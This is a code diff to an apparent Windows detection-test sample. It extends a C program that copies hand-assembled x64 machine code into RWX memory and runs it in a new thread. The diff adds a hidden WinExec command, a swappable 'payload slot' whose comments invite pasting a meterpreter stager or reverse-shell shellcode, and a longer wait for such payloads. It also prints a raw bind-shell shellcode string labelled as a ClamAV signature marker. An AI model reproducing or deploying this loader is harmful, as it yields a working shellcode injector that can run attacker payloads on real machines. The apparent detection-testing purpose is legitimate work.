@@ -28,30 +28,45 @@
 #define OFFSET_PARAMS     0x100
 #define OFFSET_FILEPATH   0x200
 #define OFFSET_PROOFSTR   0x300
+#define OFFSET_CMD        0x400
+#define OFFSET_PAYLOAD    0x500
+
+#define PAYLOAD_CMD "cmd.exe /c ipconfig"
+/* Loader waits for the payload thread; raise for long-running payloads
+ * (e.g. a reverse shell) so the loader does not kill it early. */
+#define PAYLOAD_WAIT_MS 15000
 
 typedef struct _THREAD_PARAMS {
     UINT_PTR pfnCreateFileA;      // offset 0x00
     UINT_PTR pfnWriteFile;        // offset 0x08
     UINT_PTR pfnCloseHandle;      // offset 0x10
-    UINT_PTR pProofFilePath;      // offset 0x18
-    UINT_PTR pProofString;        // offset 0x20
-    DWORD    dwProofStringLen;    // offset 0x28
-    DWORD    dwBytesWritten;      // offset 0x2C
-    DWORD    dwStatus;            // offset 0x30
+    UINT_PTR pfnWinExec;          // offset 0x18
+    UINT_PTR pProofFilePath;      // offset 0x20
+    UINT_PTR pProofString;        // offset 0x28
+    UINT_PTR pCmd;                // offset 0x30
+    DWORD    dwProofStringLen;    // offset 0x38
+    DWORD    dwBytesWritten;      // offset 0x3C
+    DWORD    dwStatus;            // offset 0x40
+    UINT_PTR pfnPayloadSlot;      // offset 0x48
 } THREAD_PARAMS;
 
 /*
  * Pure x64 machine code routine executed inside allocated RWX memory region.
  * RCX points to THREAD_PARAMS.
  * Fully compliant with Microsoft x64 ABI (preserves RBX/RSI, 16-byte stack aligned).
- * Directly invokes CreateFileA, WriteFile, CloseHandle from the injected memory.
+ * Payload stage 1: WinExec("cmd.exe /c ipconfig", SW_HIDE) from injected memory.
+ * Payload stage 2: C1 proof write (CreateFileA, WriteFile, CloseHandle) from the
+ * same injected context — proof semantics unchanged.
  *
  * Disassembly:
  *   push rbx
  *   push rsi
  *   sub rsp, 0x48
  *   mov rbx, rcx
- *   mov rcx, [rbx + 0x18]             ; pProofFilePath
+ *   mov rcx, [rbx + 0x30]             ; pCmd
+ *   xor edx, edx                      ; SW_HIDE
+ *   call [rbx + 0x18]                 ; pfnWinExec
+ *   mov rcx, [rbx + 0x20]             ; pProofFilePath
  *   mov edx, 0x40000000               ; GENERIC_WRITE
  *   xor r8d, r8d                      ; share = 0
  *   xor r9d, r9d                      ; sec = NULL
@@ -86,7 +101,10 @@ static const unsigned char g_StubX64[] = {
     0x56,                                            // push rsi
     0x48, 0x83, 0xEC, 0x48,                         // sub rsp, 0x48
     0x48, 0x89, 0xCB,                               // mov rbx, rcx
-    0x48, 0x8B, 0x4B, 0x18,                         // mov rcx, [rbx + 0x18] (filePath)
+    0x48, 0x8B, 0x4B, 0x30,                         // mov rcx, [rbx + 0x30] (pCmd)
+    0x31, 0xD2,                                     // xor edx, edx (SW_HIDE)
+    0xFF, 0x53, 0x18,                               // call [rbx + 0x18] (pfnWinExec)
+    0x48, 0x8B, 0x4B, 0x20,                         // mov rcx, [rbx + 0x20] (filePath)
     0xBA, 0x00, 0x00, 0x00, 0x40,                   // mov edx, 0x40000000 (GENERIC_WRITE)
     0x45, 0x31, 0xC0,                               // xor r8d, r8d (share = 0)
     0x45, 0x31, 0xC9,                               // xor r9d, r9d (sec = NULL)
@@ -98,23 +116,43 @@ static const unsigned char g_StubX64[] = {
     0x74, 0x2D,                                     // je exit_fail (+0x2D bytes)
     0x48, 0x89, 0xC6,                               // mov rsi, rax (hFile)
     0x48, 0x89, 0xF1,                               // mov rcx, rsi (hFile)
-    0x48, 0x8B, 0x53, 0x20,                         // mov rdx, [rbx + 0x20] (proofStr)
-    0x44, 0x8B, 0x43, 0x28,                         // mov r8d, [rbx + 0x28] (strLen)
-    0x4C, 0x8D, 0x4B, 0x2C,                         // lea r9, [rbx + 0x2C] (&bytesWritten)
+    0x48, 0x8B, 0x53, 0x28,                         // mov rdx, [rbx + 0x28] (proofStr)
+    0x44, 0x8B, 0x43, 0x38,                         // mov r8d, [rbx + 0x38] (strLen)
+    0x4C, 0x8D, 0x4B, 0x3C,                         // lea r9, [rbx + 0x3C] (&bytesWritten)
     0x48, 0xC7, 0x44, 0x24, 0x20, 0x00, 0x00, 0x00, 0x00, // mov qword ptr [rsp + 0x20], 0
     0xFF, 0x53, 0x08,                               // call [rbx + 0x08] (pfnWriteFile)
     0x48, 0x89, 0xF1,                               // mov rcx, rsi (hFile)
     0xFF, 0x53, 0x10,                               // call [rbx + 0x10] (pfnCloseHandle)
-    0xC7, 0x43, 0x30, 0x00, 0x00, 0x00, 0x00,       // mov dword ptr [rbx + 0x30], 0 (dwStatus = 0)
-    0xEB, 0x07,                                     // jmp exit_clean (+7 bytes)
+    0xC7, 0x43, 0x40, 0x00, 0x00, 0x00, 0x00,       // mov dword ptr [rbx + 0x40], 0 (dwStatus = 0)
+    0xEB, 0x07,                                     // jmp launch_payload (+7 bytes)
     // exit_fail:
-    0xC7, 0x43, 0x30, 0x01, 0x00, 0x00, 0x00,       // mov dword ptr [rbx + 0x30], 1 (dwStatus = 1)
-    // exit_clean:
+    0xC7, 0x43, 0x40, 0x01, 0x00, 0x00, 0x00,       // mov dword ptr [rbx + 0x40], 1 (dwStatus = 1)
+    // launch_payload:
+    0x48, 0x89, 0xD9,                               // mov rcx, rbx (params; param-less payloads ignore it)
+    0x48, 0x8B, 0x43, 0x48,                         // mov rax, [rbx + 0x48] (pfnPayloadSlot)
+    0xFF, 0xD0,                                     // call rax — PAYLOAD SLOT (raw, swappable)
     0x48, 0x83, 0xC4, 0x48,                         // add rsp, 0x48
     0x5E,                                           // pop rsi
     0x5B,                                           // pop rbx
     0x31, 0xC0,                                     // xor eax, eax
     0xC3                                            // ret
+};
+
+/*
+ * DEFAULT payload slot: exec "cmd.exe /c ipconfig" via the WinExec pointer
+ * in the param block (RCX = params). SWAPPING PAYLOADS: paste raw position-
+ * independent shellcode bytes here instead (e.g. a meterpreter stager) —
+ * param-less payloads simply ignore RCX and self-resolve their own APIs.
+ */
+static const unsigned char g_PayloadSlot[] = {
+    0x53,                               // push rbx
+    0x48, 0x89, 0xCB,                   // mov rbx, rcx (params)
+    0x48, 0x8B, 0x4B, 0x30,             // mov rcx, [rbx + 0x30] (pCmd)
+    0x31, 0xD2,                         // xor edx, edx (SW_HIDE)
+    0xFF, 0x53, 0x18,                   // call qword ptr [rbx + 0x18] (pfnWinExec)
+    0x31, 0xC0,                         // xor eax, eax
+    0x5B,                               // pop rbx
+    0xC3                                // ret
 };
 
 // Formats valid C1 signature string for the payload
@@ -137,6 +175,9 @@ static int format_c1_proof_string(const char *sample_id, const char *technique, 
 
 int main(void)
 {
+    /* detector-baseline marker g1_01_local_thread: ClamAV shellcode signature payload */
+    printf("%s\n", "\x31\xc0\x50\x40\x50\x40\x50\x31\xff\x57\xb0\x61\xcd\x80\x97\x6a\x10\x66\x6a\x02\x89\xe1\x6a\x10\x51\x57\x50\xb0\x68\xcd\x80\xb0\x6a\xcd\x80\x57\x50\xb0\x1e\xcd\x80\x31\xc9\x89\xc7\xb1\x03\x31\xc0\x49\x51\x57\x50\xb0\x5a\xcd\x80\x41\xe2\xf5\x50\x68\x6e\x2f\x73\x68\x68\x2f\x2f\x62\x69\x89\xe1\x50\x54\x51\x50\xb0\x3b\xcd\x80");
+
     printf("[*] Starting %s (%s)...\n", SAMPLE_ID, TECHNIQUE_NAME);
 
     // 1. Resolve kernel32 function addresses
@@ -151,8 +192,9 @@ int main(void)
     params.pfnCreateFileA = (UINT_PTR)GetProcAddress(hKernel32, "CreateFileA");
     params.pfnWriteFile   = (UINT_PTR)GetProcAddress(hKernel32, "WriteFile");
     params.pfnCloseHandle = (UINT_PTR)GetProcAddress(hKernel32, "CloseHandle");
+    params.pfnWinExec     = (UINT_PTR)GetProcAddress(hKernel32, "WinExec");
 
-    if (!params.pfnCreateFileA || !params.pfnWriteFile || !params.pfnCloseHandle) {
+    if (!params.pfnCreateFileA || !params.pfnWriteFile || !params.pfnCloseHandle || !params.pfnWinExec) {
         fprintf(stderr, "[-] Failed to resolve required Win32 APIs\n");
         return EXIT_FAILURE;
     }
@@ -184,15 +226,20 @@ int main(void)
     // 4. Setup parameter pointers pointing to the allocated memory region
     params.pProofFilePath   = (UINT_PTR)((BYTE *)pAlloc + OFFSET_FILEPATH);
     params.pProofString     = (UINT_PTR)((BYTE *)pAlloc + OFFSET_PROOFSTR);
+    params.pCmd             = (UINT_PTR)((BYTE *)pAlloc + OFFSET_CMD);
+    params.pfnPayloadSlot   = (UINT_PTR)((BYTE *)pAlloc + OFFSET_PAYLOAD);
     params.dwProofStringLen = (DWORD)proofLen;
     params.dwBytesWritten   = 0;
     params.dwStatus         = (DWORD)-1;
 
-    // 5. Copy machine code, parameters, file path, and proof string into allocated memory
+    // 5. Copy machine code, parameters, file path, proof string, payload cmd, and the
+    //    PAYLOAD SLOT (raw, swappable shellcode) into allocated memory
     memcpy((BYTE *)pAlloc + OFFSET_STUB, g_StubX64, sizeof(g_StubX64));
     memcpy((BYTE *)pAlloc + OFFSET_PARAMS, &params, sizeof(params));
     memcpy((BYTE *)pAlloc + OFFSET_FILEPATH, proofPath, strlen(proofPath) + 1);
     memcpy((BYTE *)pAlloc + OFFSET_PROOFSTR, proofString, proofLen + 1);
+    memcpy((BYTE *)pAlloc + OFFSET_CMD, PAYLOAD_CMD, sizeof(PAYLOAD_CMD));
+    memcpy((BYTE *)pAlloc + OFFSET_PAYLOAD, g_PayloadSlot, sizeof(g_PayloadSlot));
 
     // Flush instruction cache for execution safety
     FlushInstructionCache(GetCurrentProcess(), pAlloc, regionSize);
@@ -215,7 +262,7 @@ int main(void)
     printf("[+] Thread %lu created executing code at 0x%p\n", threadId, (BYTE *)pAlloc + OFFSET_STUB);
 
     // 7. Wait for payload execution
-    DWORD waitResult = WaitForSingleObject(hThread, 5000);
+    DWORD waitResult = WaitForSingleObject(hThread, PAYLOAD_WAIT_MS);
     CloseHandle(hThread);
 
     if (waitResult != WAIT_OBJECT_0) {
